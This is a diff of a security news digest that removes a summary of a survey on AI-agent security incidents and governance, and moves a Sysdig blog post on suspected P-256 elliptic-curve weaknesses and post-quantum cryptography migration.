-In its quickstart guide, the company shows how to test a built-in policy that requires application names to start with an approved department prefix. Administrators assign the rule in report-only mode and use Microsoft Graph Explorer to simulate requests without creating applications. Creating and activating the assignment requires a Microsoft Entra ID Governance service plan.
-
-Writing and evaluating custom policies
-
-Organizations can write custom policies in Rego, the declarative language used by Open Policy Agent, and manage them through Microsoft Graph APIs. Administrators can use report-only mode and review evaluation audit logs to see how a policy handles real requests before enabling enforcement.
-
 ### [Nearly 6 in 10 cybersecurity openings require business skills, Accenture finds](https://news.google.com/rss/articles/CBMirwFBVV95cUxObF9PbkZscHNxN3BVM0NRM2tmcWZnMHFKckJCTHhWajE0d2FjM0h3QVdmRmhlOFVubmpjbGQxZ0xxTzc5WXg1Rk1PLWJhc2JpTERfMkg1VWlwVFNkQ3VnWmhXaF9IWVdQR3hXZHh3Tm96RmVkb1VTa1AxRVpsa3NldFFHcC1xbFU4N3dnOWtnU2Z2ZFpyM0JHMzBQdVltMFkxaTctWjVxVGNHYU9YVVlJ?oc=5)
 2026-12-11 · Google News: Accenture · Accenture
 
@@ -107155,58 +105687,8 @@ The researcher published a workaround that rewrites server responses to strip th
 ### [Resilient manufacturing: Seven no-regret investments for uncertainty](https://news.google.com/rss/articles/CBMitAFBVV95cUxQVzc3bmJlWjdSYjRfOUhxSVc0NG05VGpFWjBUaEVTNmFoSzVQQjVqdWZ0RFZNWGUwRHZDQ1hkRERaakstZFFmVXltaEVxWTd3XzI3LVFpVmt5eW1jMHNDTEotV2dXUVlnUDJTNG1wOHNaajlCOTBGUHQwX2VSSkpnMFphMmdTVUlNY3RkNWtKVzhqeHBWbk1ERXhydUUzMEZfamo4UUpRNmxnSWp6R05ESjY3YlE?oc=5)
 2026-12-11 · Google News: PwC · Secureworks
 
-### [Should organizations be required to maintain a human-controlled kill switch for AI agents?](https://www.helpnetsecurity.com/2026/12/11/harness-ai-agent-incidents-report/)
-2026-12-11 · Help Net Security
-
-> Share of organizations that discovered an agent i n a dep art ment that security or IT was not aware of, at le ast once
-
-AI agents with access to production systems write code, move data and take actions. A single misstep can expose customer data or disrupt financial systems before anyone notices, according to Harness’ The State of AI Agent Security 2026 report.
-
-Agents are overstepping their boundaries
-
-Forty-one percent of organizations run more than 1,000 agents in production. Eighty-one percent experienced an agent-related incident in the past year, and 59% experienced more than one. Agents had accessed data or systems outside their intended scope and taken consequential actions without human approval.
-
-The average is 18,000 agents in widespread production. On average, 39% of new applications include at least one autonomous AI agent.
-
-Security teams keep finding agents they missed
-
-Most respondents said their security teams could see every agent in the business and were prepared to detect and respond to a misbehaving agent. They said their policies for governing AI agents were mandatory, consistently applied and enforced through technical controls.
-
-Share of organizations that discovered an agent i n a dep art ment that security or IT was not aware of, at le ast once. (Source: Harness)
-
-Sixty-six percent found agents that security or IT hadn’t known about in software development, coding or testing. Sixty-two percent found them in customer service, sales or marketing. Most respondents said shadow agents were a bigger blind spot than shadow IT.
-
-Agents go live before security can review them
-
-Organizations use a mix of controls to find agents, map what they can interact with, limit what they can access and govern the actions they can take. The report identifies connections to outside systems as a weak point. Agents use Model Context Protocol (MCP) servers to connect to tools and data, making those servers part of the AI supply chain. Oversight of MCP use was one of the least common controls.
-
-Companies use automated discovery tools, ask developers what they’ve built and check AI spending with finance teams to find agents. Only 52% said developers give security teams a chance to review agents before they go into production.
-
-The most common barrier was that security teams couldn’t keep up with the number of agents they needed to review. Respondents cited a shortage of specialist skills, a lack of standards and best practices, limited visibility into what agents do and too little time for developers to prioritize security. Other barriers included limited automation of governance processes, budget constraints and poor collaboration across teams.
-
-AI writes code as more teams build agents
-
-Two trends widen the attack surface before an agent runs. AI writes or modifies application code, and teams outside IT build and deploy their own agents.
-
-Developers are responsible for code they didn’t write and may only partly understand, and tend to trust AI-generated code more than security teams think they should. Some organizations skip additional automated scans or manual reviews of that code.
-
-Some organizations allow finance, HR and customer service teams to deploy their own agents without formal IT or security approval. Those agents may need access to financial data, employee information or customer records to do their work.
-
-Owning and paying for agent security
-
-Developers, platform engineers, security teams and the business units building their own assistants can all have a role in securing agents. Some organizations give a dedicated team responsibility for agent security. Others divide the work across teams. Shared responsibility can slow the response when an agent goes off course and teams have to work out who should intervene.
-
-Most respondents said organizations should be legally required to maintain a human-controlled kill switch for AI agents.
-
-“You can’t govern an agent you don’t know exists, and right now most organizations have agents they don’t know about,” said Martin Reynolds, a Field CTO.
-
-Some organizations let departments build their own agents under centralized governance so security teams can see what’s being deployed. In others, departments build agents in isolation and don’t share information about them.
-
-Sixty-three percent of organizations have less than $1 million a year to secure AI agents. Some plan to shift money from other areas of the business. Others expect the teams building agents to cover the cost.
-
-Pressure to get agents into production can lead employees to bypass security controls. Sixty-four percent of respondents said employees bypass controls that slow deployment.
-
-Sweet Security: Proactive runtime security for cloud and AI
+### [Beyond the SaaSpocalypse: Reinventing Growth in Software](https://news.google.com/rss/articles/CBMimAFBVV95cUxQVWFDaEZ6V0pRbXZteVk3eDNkczNZa1drWjMxRVU5VnJZa1ZKaE56RFlxUnZESXF6WkRQYTFHVTdocTc5ZXVKSzNIcFZiZlFoZGlqeEJUd0R1TXAzNWhIUi04RnV6WWFsanBzZ3dZYUV4V0t6SnZMZkEwT3liMzg3RXk4cEVFeEpMQmE3bGFsYkQ1SmF3d3NCQw?oc=5)
+2026-12-11 · Google News: PwC · PwC
 
 ### [Risky Bulletin: Repent, ye sinners, for the IIS cybergeddon acometh](https://risky.biz/RBNEWS645/)
 2026-12-11 · Risky Business News
@@ -107626,6 +106108,223 @@ Then rehearse: give an agent the logs from a past incident and see how long it t
 
 We’d like to hear what you’ve tried in your organization, and what has and hasn’t worked, and where you still need support. Reach out to your account team to provide feedback, or send an email to cyber-defenders@anthropic.com.
 
+### [PQC migration: Find your 256-bit elliptic curves before March 2027](https://webflow.sysdig.com/blog/pqc-migration-find-your-256-bit-elliptic-curves-before-march-2027)
+2026-12-11 · Falco / Sysdig Blog · Falco / Sysdig
+
+> Researchers at each company independently found the cryptographic weaknesses while testing unreleased models, and reported them to the US government
+
+On December 5, 2026, Anthropic and OpenAI confirmed what the security community had assumed for three days: the discoveries the NSA referred to in its December 2 advisory came from research at the two frontier AI labs. Researchers at each company independently found the cryptographic weaknesses while testing unreleased models, and reported them to the US government.
+
+Unfortunately for defenders, the most important part of the announcement was left out. Like the NSA, the frontier labs’ joint statement didn't say which encryption algorithms were affected. However, between analyses by security researchers and disclosures made by organizations behind major browsers, it appears that P-256 is the curve in question.
+
+Post-quantum cryptography (PQC) and computing will remain a headline well into 2027. In a blog we published on December 4, our advice was to hurry up, not panic, and start with an inventory. That still holds, but the story has already evolved.
+
+Let’s explore what has been confirmed in the last week, and how Sysdig can help.
+
+What Anthropic and OpenAI confirmed (and what they left out)
+
+Here’s what stands out about Anthropic and OpenAI’s joint statement:
+
+They found it separately. "In recent months, while testing unreleased models, researchers at Anthropic and OpenAI separately found weaknesses in some of the cryptography that protects the internet."
+
+They never specified what was found, where, or when.
+
+They reported it to the government. The statement says the labs "promptly reported these weaknesses to the US government" and that "the government referred to these discoveries in its December 2 announcement."
+
+That's the link between the labs and the NSA advisory that was previously missing.
+
+It's a math problem, not a bug. "The weaknesses are in the underlying mathematics and have always existed."
+
+There's no patch for this, only migration to a more secure encryption method. Migration has been encouraged for the last few years. This is the fire to really get things moving.
+
+NIST's post-quantum standards are not affected. The statement says the findings "do not affect NIST's post-quantum standards and they aren't an immediate threat to the public."
+
+This means migration should be to the NIST standards: ML-KEM and ML-DSA.
+
+They're moving their own systems. Both companies are "aggressively bringing forward the migration of our own systems from several years out to the first half of 2027, with critical systems finishing migration earlier."
+
+This matters. It indicates that all organizations need to take the steps to start moving.
+
+They're keeping the details. Access to the findings is restricted, and the labs "are not publishing our methods or exact discovery timelines."
+
+All we need to know is that now is the time to begin migration to NIST standards. No one needs to know what the weaknesses are to understand that, including adversaries.
+
+The lattice papers and the NSA advisory
+
+The labs’ announcement is a net new finding. They say it’s unrelated to Anthropic’s lattice cryptography papers shared on November 30, which some security professionals initially thought the NSA advisory was referencing.
+
+Nevertheless, the lattice work is real research, and the CIRG assessment still stands: the attack is asymptotic, the scale is "galactic," and ML-KEM and ML-DSA remain the destination for every migrating organization. Two separate stories landed in the same week, but the NSA advisory should be the one shifting your calendar.
+
+Why the evidence points to P-256 (though it still remains officially unconfirmed)
+
+No government agency or frontier AI lab with a name attached has confirmed which algorithm is behind the research. Many independent signals point in the same direction, though. Those include:
+
+Source
+
+What it says
+
+NSA advisory, Dec 2
+
+Inventory step flags algorithms "not approved in CNSA 2.0 or CNSA 1.0 (e.g., DSA, elliptic curves other than P-384 or P-521 for ECDH or ECDSA, EdDSA, deprecated Diffie-Hellman groups, pairing-based cryptography)." RSA is not called out.
+
+Google Chrome, Dec 3
+
+"As of March 15, 2027, Chrome intends to stop trusting Certification Authority (CA) keys using ECDSA P-256 (secp256r1)."
+
+Mozilla, Dec 3
+
+Says the nature of the discoveries "has not been disclosed to Mozilla," but it understands there has been "a substantial advance in classical cryptanalysis of at least one widely deployed public-key cryptosystem."
+
+Let's Encrypt, Dec 3
+
+Recommends ACME clients default to 384-bit ECDSA and 3072-bit RSA.
+
+Filippo Valsorda, Dec 2 and Dec 4
+
+Reads the advisory as saying 256-bit elliptic curves (P-256, X25519, Ed25519) "are likely broken or significantly weaker than we thought." Says the AI-lab origin points to a classical attack, since no quantum algorithm would present a significant threat without major progress in quantum hardware. On December 4, asked whether he stands by it: "Yes. Completely."
+
+Bruce Schneier, Dec 3 update
+
+"I just heard from a reliable source that ECC P-256 was broken... I don't know the details (and they matter), but other things are safe (for now)."
+
+Matt Huang and Nadim Kobeissi, Dec 4-5
+
+Huang says he was briefed and that the attacks are classical and apply to "not just a single curve." Kobeissi says 128-bit-security curves look "partially weakened without being broken outright."
+
+There's also dissent worth considering. Blockstream researcher Jonas Nick has said the evidence for a broken 256-bit curve is "very thin", since the advisory still recommends the larger P-384 curve. Chris Krebs has noted that a weakness doesn't necessarily translate into a practical attack against deployed systems.
+
+One estimate from Ledger CTO Charles Guillemet puts an attack at roughly $860 billion in rented GPUs per key, or $1.5 billion to $15 billion with custom chips. That should calm any fear that this may happen anytime soon.
+
+What "broken" actually means in cryptography
+
+Schneier's December 8 essay is the best definition and reminder here. Cryptographers use "broken" to mean weaker than expected, not "someone can read your encrypted email now." He explains that an attack needing a planet-sized computer and a tenth of the age of the universe still counts as a significant break, because it means the math moved.
+
+Regarding the elliptic-curve finding, Schneier points to evidence that the NSA knew about this type of attack a decade ago, but also says it isn’t practical enough to subvert any real-world security yet. No surprises there. The real takeaway from the essay is that AI-driven cryptanalysis is speeding up, so organizations need to be crypto-agile and be able to swap algorithms as easily as they patch systems. (That’s not panning out so well right now, though, is it?)
+
+So public record has yet to name the algorithm, but the weight of independent signals points to 256-bit elliptic curves and a classical attack. However, the cost of carrying out a successful attack is probably high enough that this is only currently a nation-state problem. But because the labs say these weaknesses have always existed and AI keeps getting better at finding them, this will change in due time.
+
+What Google Chrome's March 15, 2027 P-256 deadline means for your certificates
+
+Google Chrome's announcement is the clearest public action deadline, so it's worth reading closely, but it’s still not an official release of what’s going on.
+
+It targets CA keys, not every P-256 key. Websites whose certificates chain to a P-256 CA will need a new certificate from a CA that doesn't use a P-256 key, ideally one that's CNSA 1.0 compliant.
+
+The failure mode is loud. After March 15, 2027, Chrome plans to show a full-page interstitial to users visiting sites whose TLS certificates chain to an ECDSA P-256 CA.
+
+Google went further than the deadline. It strongly encourages operators to move their own server keys off P-256 and to adopt hybrid ML-KEM key agreement (X25519MLKEM768).
+
+It says nothing about why. Again, the Chrome announcement never mentions the discoveries, but a hard trust deadline on a class of root keys seems more like an inference than a hunch. This aligns with the 2027 Let’s Encrypt and Cloudflare deadline shifts too.
+
+Where to find P-256 in your environment
+
+We suggest asking first: which endpoints already negotiate a hybrid post-quantum key exchange? Then, there’s a second question to ask: where do 256-bit curves sit in your chains of trust?
+
+P-256 isn't one thing. It shows up in several places, and each one fails differently:
+
+Key exchange. TLS connections that negotiate P-256 or X25519 without an ML-KEM hybrid are what are at risk for harvest-now-decrypt-later attacks. Valsorda's guidance is to drop 256-bit curve key exchange first, by moving to ML-KEM hybrids.
+
+Certificate chains. A P-256 CA key anywhere in the chain is what triggers Chrome's March 15 distrust. Leaf certificates with P-256 keys aren't covered by that rule, but they're still on the migration list.
+
+Signatures and tokens. JWTs signed with ES256, ECDSA SSH keys, code and image signing keys, and cloud KMS keys on P-256 are all signature-side exposure. Migration of authentication encryption was previously a lower priority because breaking it later doesn't expose past conversations. But with the accelerated pace of AI research, it's moving up.
+
+One key detail makes the hybrid useful even under uncertainty. X25519MLKEM768 runs a classical exchange and ML-KEM together, and an attacker has to break both. If the classical half turns out to be weaker than we thought, the ML-KEM half still holds. That's why the NSA, per Valsorda's reading, is explicitly allowing it.
+
+For systems that can't move to a hybrid yet, the stopgaps are consistent across sources: P-384 for key exchange (Mozilla notes it works even on TLS 1.2 servers), and RSA 3072 or P-384 for authentication and PKI roots.
+
+How Sysdig can help
+
+Where the world stands on PQC migration has changed in just a few days. Sysdig’s engineers and customer support team is prepared to help:
+
+Capability
+
+What it does
+
+Status
+
+Docs
+
+CLI Scanner cryptography findings
+
+Detects certificates and public keys in an image's well-known locations (trust stores, SSH, web servers, Kubernetes PKI). Classifies each by key and signature algorithm and raises a finding when it's Insecure, At Risk, Interim, or unrecognized. ML-KEM, ML-DSA, and SLH-DSA raise none.
+
+Live in CLI Scanner v1.34.0. Customers must upgrade.
+
+CLI Scanner (VM mode) and release notes
+
+Cryptography findings in Supply Chain
+
+The same key and certificate findings in the Sysdig platform, filterable by cipher.
+
+Available in some regions beginning December 9. Customers should continue to check as other regions are updated.
+
+Supply Chain findings
+
+TLS and SSH visibility
+
+Validated Network Exposure now records TLS versions, key exchange group, cipher suite, and certificate key and signature details for exposed endpoints, plus SSH key exchange and host key algorithms. Searchable in Graph Search, so you can ask which endpoints negotiate X25519MLKEM768 and which still negotiate X25519 alone.
+
+Live in AWS and GCP. Requires Validated Network Exposure to be enabled. Limits: compute hosts only, not Kubernetes workloads; TLS on common web ports and SSH on port 22.
+
+Validated Exposure, use cases, and Graph Search
+
+Sysdig Post-Quantum Readiness policy (CSPM)
+
+Flags load balancers, API gateways, and Linux hosts that could use post-quantum key exchange but don't. Inventories RSA and ECC keys in AWS KMS and GCP Cloud KMS. We also tightened existing cryptography checks.
+
+Live in AWS and GCP. Customers must opt in and turn it on.
+
+Posture policies
+
+Threat Intelligence Feed
+
+Sorts your internet-facing endpoints into broken, quantum-vulnerable, interim, and no post-quantum key exchange, and says what to fix first.
+
+Live in the Threat Intelligence feed. Endpoint results need Validated Network Exposure to be manually enabled.
+
+Threat Intelligence
+
+Managed Risks
+
+Two new managed Risks: Publicly Exposed Host Using Broken Cryptography (High) and Publicly Exposed Host Without Post-Quantum Key Exchange (Medium). Hosts only for now.
+
+Available
+
+Risk definitions
+
+Runtime detections
+
+An initial set of four rules to detect weak or legacy cryptography still in use, in line with the NSA's guidance.
+
+Rolling out the week of December 14.
+
+Linux Falco library
+
+With Sysdig, know where your 256-bit curves, weak keys, and non-hybrid endpoints are. While the algorithm is unpublished, there is no way to detect an attack at the workload level. The runtime rules are a backstop for the NSA's "weak, legacy cryptography still in use" advice, which is the part of this you can actually act on. Inventory first, then detections to catch backsliding.
+
+Six steps to take now: P-256 and PQC migration checklist
+
+You can't migrate everything in a day. Here's what's worth starting now:
+
+Check your certificate chains for P-256 CA keys. Run the check below against every public endpoint, and ask your CA or hosting provider about replacements before March 15, 2027.
+
+Turn on X25519MLKEM768 wherever you terminate TLS. Load balancers, ingress controllers, and CDNs first. Where you can't, enable P-384 key exchange as the interim.
+
+Automate certificate issuance. Mozilla's advice is to support ACME so you can replace certificates without a human in the loop. If Chrome sets another deadline, this is the difference between a ticket and a fire drill.
+
+Hunt for P-256 outside TLS. Look for ES256 JWTs, ECDSA SSH keys, image and code signing keys, and KMS keys on P-256 because they won't show up in a certificate scan.
+
+Ask your vendors the same question. Which of your suppliers terminate TLS for you, sign your artifacts, or hold your keys, and what are their dates? Cloudflare has said it will require its critical vendors to use PQC. You can ask the same of yours.
+
+Practice the swap. Both CIRG and the NCSC stress agility. If rotating a certificate takes a quarter, you've found your actual risk.
+
+The bottom line
+
+You don't need the algorithm's name to know what to do. The evidence points to 256-bit elliptic curves, though it hasn’t been officially confirmed, and Chrome's March 15, 2027 deadline is firm regardless. Get your key exchange onto a hybrid, find the 256-bit curves in your chains of trust, and make sure you can swap an algorithm without an excessive project plan.
+
+While an attack like this is expensive today, AI is getting better at finding these kinds of weaknesses all the time. The teams that can rotate quickly will adapt in days, not quarters, and stay ahead of potential threats.
+
+Sysdig will continue to publish more information as it becomes available.
+
 ### [Evaluating and tuning GPT-Live conversations with Audio Understanding](https://developers.openai.com/blog/evaluating-gpt-live-with-audio-understanding)
 2026-12-11 · OpenAI Blog
 
@@ -107908,223 +106607,6 @@ If you’d like to automate the loop, you can give Codex a goal and a stopping p
 Tune the shopping assistant’s GPT-Live voice using the rubric above. In each round, change one session instruction or revise the voice description and generate a new voice. Replay the same caller recordings and use Audio Understanding to score the replies against the rubric. Compare the results with the best run so far. Save the prompts, voice IDs, recordings, and scores. Stop after ten rounds or when every relevant criterion earns a Full pass. Flag any regressions and anything you couldn’t score.
 
 Two calls can have the same transcript and yet leave a customer with very different impressions. Thanks to Audio Understanding, you can use details you hear in one call to create checks, run them across hundreds of other calls, and improve your audio-based experiences.
-
-### [PQC migration: Find your 256-bit elliptic curves before March 2027](https://webflow.sysdig.com/blog/pqc-migration-find-your-256-bit-elliptic-curves-before-march-2027)
-2026-12-11 · Falco / Sysdig Blog · Falco / Sysdig
-
-> Researchers at each company independently found the cryptographic weaknesses while testing unreleased models, and reported them to the US government
-
-On December 5, 2026, Anthropic and OpenAI confirmed what the security community had assumed for three days: the discoveries the NSA referred to in its December 2 advisory came from research at the two frontier AI labs. Researchers at each company independently found the cryptographic weaknesses while testing unreleased models, and reported them to the US government.
-
-Unfortunately for defenders, the most important part of the announcement was left out. Like the NSA, the frontier labs’ joint statement didn't say which encryption algorithms were affected. However, between analyses by security researchers and disclosures made by organizations behind major browsers, it appears that P-256 is the curve in question.
-
-Post-quantum cryptography (PQC) and computing will remain a headline well into 2027. In a blog we published on December 4, our advice was to hurry up, not panic, and start with an inventory. That still holds, but the story has already evolved.
-
-Let’s explore what has been confirmed in the last week, and how Sysdig can help.
-
-What Anthropic and OpenAI confirmed (and what they left out)
-
-Here’s what stands out about Anthropic and OpenAI’s joint statement:
-
-They found it separately. "In recent months, while testing unreleased models, researchers at Anthropic and OpenAI separately found weaknesses in some of the cryptography that protects the internet."
-
-They never specified what was found, where, or when.
-
-They reported it to the government. The statement says the labs "promptly reported these weaknesses to the US government" and that "the government referred to these discoveries in its December 2 announcement."
-
-That's the link between the labs and the NSA advisory that was previously missing.
-
-It's a math problem, not a bug. "The weaknesses are in the underlying mathematics and have always existed."
-
-There's no patch for this, only migration to a more secure encryption method. Migration has been encouraged for the last few years. This is the fire to really get things moving.
-
-NIST's post-quantum standards are not affected. The statement says the findings "do not affect NIST's post-quantum standards and they aren't an immediate threat to the public."
-
-This means migration should be to the NIST standards: ML-KEM and ML-DSA.
-
-They're moving their own systems. Both companies are "aggressively bringing forward the migration of our own systems from several years out to the first half of 2027, with critical systems finishing migration earlier."
-
-This matters. It indicates that all organizations need to take the steps to start moving.
-
-They're keeping the details. Access to the findings is restricted, and the labs "are not publishing our methods or exact discovery timelines."
-
-All we need to know is that now is the time to begin migration to NIST standards. No one needs to know what the weaknesses are to understand that, including adversaries.
-
-The lattice papers and the NSA advisory
-
-The labs’ announcement is a net new finding. They say it’s unrelated to Anthropic’s lattice cryptography papers shared on November 30, which some security professionals initially thought the NSA advisory was referencing.
-
-Nevertheless, the lattice work is real research, and the CIRG assessment still stands: the attack is asymptotic, the scale is "galactic," and ML-KEM and ML-DSA remain the destination for every migrating organization. Two separate stories landed in the same week, but the NSA advisory should be the one shifting your calendar.
-
-Why the evidence points to P-256 (though it still remains officially unconfirmed)
-
-No government agency or frontier AI lab with a name attached has confirmed which algorithm is behind the research. Many independent signals point in the same direction, though. Those include:
-
-Source
-
-What it says
-
-NSA advisory, Dec 2
-
-Inventory step flags algorithms "not approved in CNSA 2.0 or CNSA 1.0 (e.g., DSA, elliptic curves other than P-384 or P-521 for ECDH or ECDSA, EdDSA, deprecated Diffie-Hellman groups, pairing-based cryptography)." RSA is not called out.
-
-Google Chrome, Dec 3
-
-"As of March 15, 2027, Chrome intends to stop trusting Certification Authority (CA) keys using ECDSA P-256 (secp256r1)."
-
-Mozilla, Dec 3
-
-Says the nature of the discoveries "has not been disclosed to Mozilla," but it understands there has been "a substantial advance in classical cryptanalysis of at least one widely deployed public-key cryptosystem."
-
-Let's Encrypt, Dec 3
-
-Recommends ACME clients default to 384-bit ECDSA and 3072-bit RSA.
-
-Filippo Valsorda, Dec 2 and Dec 4
-
-Reads the advisory as saying 256-bit elliptic curves (P-256, X25519, Ed25519) "are likely broken or significantly weaker than we thought." Says the AI-lab origin points to a classical attack, since no quantum algorithm would present a significant threat without major progress in quantum hardware. On December 4, asked whether he stands by it: "Yes. Completely."
-
-Bruce Schneier, Dec 3 update
-
-"I just heard from a reliable source that ECC P-256 was broken... I don't know the details (and they matter), but other things are safe (for now)."
-
-Matt Huang and Nadim Kobeissi, Dec 4-5
-
-Huang says he was briefed and that the attacks are classical and apply to "not just a single curve." Kobeissi says 128-bit-security curves look "partially weakened without being broken outright."
-
-There's also dissent worth considering. Blockstream researcher Jonas Nick has said the evidence for a broken 256-bit curve is "very thin", since the advisory still recommends the larger P-384 curve. Chris Krebs has noted that a weakness doesn't necessarily translate into a practical attack against deployed systems.
-
-One estimate from Ledger CTO Charles Guillemet puts an attack at roughly $860 billion in rented GPUs per key, or $1.5 billion to $15 billion with custom chips. That should calm any fear that this may happen anytime soon.
-
-What "broken" actually means in cryptography
-
-Schneier's December 8 essay is the best definition and reminder here. Cryptographers use "broken" to mean weaker than expected, not "someone can read your encrypted email now." He explains that an attack needing a planet-sized computer and a tenth of the age of the universe still counts as a significant break, because it means the math moved.
-
-Regarding the elliptic-curve finding, Schneier points to evidence that the NSA knew about this type of attack a decade ago, but also says it isn’t practical enough to subvert any real-world security yet. No surprises there. The real takeaway from the essay is that AI-driven cryptanalysis is speeding up, so organizations need to be crypto-agile and be able to swap algorithms as easily as they patch systems. (That’s not panning out so well right now, though, is it?)
-
-So public record has yet to name the algorithm, but the weight of independent signals points to 256-bit elliptic curves and a classical attack. However, the cost of carrying out a successful attack is probably high enough that this is only currently a nation-state problem. But because the labs say these weaknesses have always existed and AI keeps getting better at finding them, this will change in due time.
-
-What Google Chrome's March 15, 2027 P-256 deadline means for your certificates
-
-Google Chrome's announcement is the clearest public action deadline, so it's worth reading closely, but it’s still not an official release of what’s going on.
-
-It targets CA keys, not every P-256 key. Websites whose certificates chain to a P-256 CA will need a new certificate from a CA that doesn't use a P-256 key, ideally one that's CNSA 1.0 compliant.
-
-The failure mode is loud. After March 15, 2027, Chrome plans to show a full-page interstitial to users visiting sites whose TLS certificates chain to an ECDSA P-256 CA.
-
-Google went further than the deadline. It strongly encourages operators to move their own server keys off P-256 and to adopt hybrid ML-KEM key agreement (X25519MLKEM768).
-
-It says nothing about why. Again, the Chrome announcement never mentions the discoveries, but a hard trust deadline on a class of root keys seems more like an inference than a hunch. This aligns with the 2027 Let’s Encrypt and Cloudflare deadline shifts too.
-
-Where to find P-256 in your environment
-
-We suggest asking first: which endpoints already negotiate a hybrid post-quantum key exchange? Then, there’s a second question to ask: where do 256-bit curves sit in your chains of trust?
-
-P-256 isn't one thing. It shows up in several places, and each one fails differently:
-
-Key exchange. TLS connections that negotiate P-256 or X25519 without an ML-KEM hybrid are what are at risk for harvest-now-decrypt-later attacks. Valsorda's guidance is to drop 256-bit curve key exchange first, by moving to ML-KEM hybrids.
-
-Certificate chains. A P-256 CA key anywhere in the chain is what triggers Chrome's March 15 distrust. Leaf certificates with P-256 keys aren't covered by that rule, but they're still on the migration list.
-
-Signatures and tokens. JWTs signed with ES256, ECDSA SSH keys, code and image signing keys, and cloud KMS keys on P-256 are all signature-side exposure. Migration of authentication encryption was previously a lower priority because breaking it later doesn't expose past conversations. But with the accelerated pace of AI research, it's moving up.
-
-One key detail makes the hybrid useful even under uncertainty. X25519MLKEM768 runs a classical exchange and ML-KEM together, and an attacker has to break both. If the classical half turns out to be weaker than we thought, the ML-KEM half still holds. That's why the NSA, per Valsorda's reading, is explicitly allowing it.
-
-For systems that can't move to a hybrid yet, the stopgaps are consistent across sources: P-384 for key exchange (Mozilla notes it works even on TLS 1.2 servers), and RSA 3072 or P-384 for authentication and PKI roots.
-
-How Sysdig can help
-
-Where the world stands on PQC migration has changed in just a few days. Sysdig’s engineers and customer support team is prepared to help:
-
-Capability
-
-What it does
-
-Status
-
-Docs
-
-CLI Scanner cryptography findings
-
-Detects certificates and public keys in an image's well-known locations (trust stores, SSH, web servers, Kubernetes PKI). Classifies each by key and signature algorithm and raises a finding when it's Insecure, At Risk, Interim, or unrecognized. ML-KEM, ML-DSA, and SLH-DSA raise none.
-
-Live in CLI Scanner v1.34.0. Customers must upgrade.
-
-CLI Scanner (VM mode) and release notes
-
-Cryptography findings in Supply Chain
-
-The same key and certificate findings in the Sysdig platform, filterable by cipher.
-
-Available in some regions beginning December 9. Customers should continue to check as other regions are updated.
-
-Supply Chain findings
-
-TLS and SSH visibility
-
-Validated Network Exposure now records TLS versions, key exchange group, cipher suite, and certificate key and signature details for exposed endpoints, plus SSH key exchange and host key algorithms. Searchable in Graph Search, so you can ask which endpoints negotiate X25519MLKEM768 and which still negotiate X25519 alone.
-
-Live in AWS and GCP. Requires Validated Network Exposure to be enabled. Limits: compute hosts only, not Kubernetes workloads; TLS on common web ports and SSH on port 22.
-
-Validated Exposure, use cases, and Graph Search
-
-Sysdig Post-Quantum Readiness policy (CSPM)
-
-Flags load balancers, API gateways, and Linux hosts that could use post-quantum key exchange but don't. Inventories RSA and ECC keys in AWS KMS and GCP Cloud KMS. We also tightened existing cryptography checks.
-
-Live in AWS and GCP. Customers must opt in and turn it on.
-
-Posture policies
-
-Threat Intelligence Feed
-
-Sorts your internet-facing endpoints into broken, quantum-vulnerable, interim, and no post-quantum key exchange, and says what to fix first.
-
-Live in the Threat Intelligence feed. Endpoint results need Validated Network Exposure to be manually enabled.
-
-Threat Intelligence
-
-Managed Risks
-
-Two new managed Risks: Publicly Exposed Host Using Broken Cryptography (High) and Publicly Exposed Host Without Post-Quantum Key Exchange (Medium). Hosts only for now.
-
-Available
-
-Risk definitions
-
-Runtime detections
-
-An initial set of four rules to detect weak or legacy cryptography still in use, in line with the NSA's guidance.
-
-Rolling out the week of December 14.
-
-Linux Falco library
-
-With Sysdig, know where your 256-bit curves, weak keys, and non-hybrid endpoints are. While the algorithm is unpublished, there is no way to detect an attack at the workload level. The runtime rules are a backstop for the NSA's "weak, legacy cryptography still in use" advice, which is the part of this you can actually act on. Inventory first, then detections to catch backsliding.
-
-Six steps to take now: P-256 and PQC migration checklist
-
-You can't migrate everything in a day. Here's what's worth starting now:
-
-Check your certificate chains for P-256 CA keys. Run the check below against every public endpoint, and ask your CA or hosting provider about replacements before March 15, 2027.
-
-Turn on X25519MLKEM768 wherever you terminate TLS. Load balancers, ingress controllers, and CDNs first. Where you can't, enable P-384 key exchange as the interim.
-
-Automate certificate issuance. Mozilla's advice is to support ACME so you can replace certificates without a human in the loop. If Chrome sets another deadline, this is the difference between a ticket and a fire drill.
-
-Hunt for P-256 outside TLS. Look for ES256 JWTs, ECDSA SSH keys, image and code signing keys, and KMS keys on P-256 because they won't show up in a certificate scan.
-
-Ask your vendors the same question. Which of your suppliers terminate TLS for you, sign your artifacts, or hold your keys, and what are their dates? Cloudflare has said it will require its critical vendors to use PQC. You can ask the same of yours.
-
-Practice the swap. Both CIRG and the NCSC stress agility. If rotating a certificate takes a quarter, you've found your actual risk.
-
-The bottom line
-
-You don't need the algorithm's name to know what to do. The evidence points to 256-bit elliptic curves, though it hasn’t been officially confirmed, and Chrome's March 15, 2027 deadline is firm regardless. Get your key exchange onto a hybrid, find the 256-bit curves in your chains of trust, and make sure you can swap an algorithm without an excessive project plan.
-
-While an attack like this is expensive today, AI is getting better at finding these kinds of weaknesses all the time. The teams that can rotate quickly will adapt in days, not quarters, and stay ahead of potential threats.
-
-Sysdig will continue to publish more information as it becomes available.
 
 ### [Quantum Computing: The Impact on AI and Cybersecurity](https://delinea.com/blog/quantum-computing-the-impact-on-ai-and-cybersecurity)
 2026-12-10 · Delinea Blog · Delinea
@@ -108883,12 +107365,6 @@ We've become very good at measuring what it costs to retain a capability. We're 
 
 Trend Predictions Roundtable 2026
 
-### [NRF, PwC launch trusted agentic commerce initiative](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPNUp4X2ZaQWNqS2N3dUZwZzdKNHpvS1c1Wm1aeGI1NThZSUpBOXZKQWlFbEN1NFlVaU1BM1ZVdU56Y1hJX1YtYzBiS2RFU2YySW5qWXVjcXdyWi1GWDY0VENnaEJqbGN0Vmd1X1FTS1BCMU5PUGxkVTdPQnYtak5vTEh1SnRZclRIWllj?oc=5)
-2026-12-10 · Google News: PwC · PwC
-
